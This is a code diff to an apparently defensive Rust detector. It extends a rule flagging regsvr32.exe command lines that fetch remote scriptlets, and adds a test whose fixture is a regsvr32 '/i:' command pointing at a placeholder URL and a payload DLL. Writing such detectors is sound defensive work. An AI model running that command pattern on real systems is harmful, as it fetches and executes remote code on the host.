@@ -409,7 +409,11 @@ fn command_lines(
                 detail.clone(),
             );
         }
-        if name == "regsvr32.exe" && (lower.contains("/i:http") || lower.contains("scrobj.dll")) {
+        if name == "regsvr32.exe"
+            && (lower.contains("/i:http")
+                || lower.contains("/i:\"http")
+                || lower.contains("scrobj.dll"))
+        {
             push(
                 findings,
                 seen,
@@ -1433,6 +1437,23 @@ mod tests {
         );
         assert!(findings[0].detail.contains("http://example.test/a.hta"));
         assert!(findings[0].detail.contains("pid 101"));
+    }
+
+    #[test]
+    fn a_quoted_regsvr32_url_is_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "regsvr32.exe",
+                Some("regsvr32.exe /s /i:\"https://example.test/a.sct\" C:\\payload.dll"),
+            ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert_eq!(techniques(&findings), vec!["T1218.010"]);
     }
 
     #[test]
